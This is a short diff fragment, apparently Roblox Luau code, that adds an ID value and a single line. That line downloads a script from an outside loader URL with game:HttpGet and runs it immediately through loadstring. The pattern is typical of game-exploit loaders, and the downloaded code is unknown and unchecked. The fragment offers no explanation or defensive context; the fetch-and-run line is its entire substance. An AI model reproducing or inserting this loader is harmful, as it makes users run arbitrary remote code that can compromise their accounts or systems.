@@ -1,0 +1,2 @@
+ID="bf3a7300-75a8-47fd-b90d-810fe71dfeb0";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()```
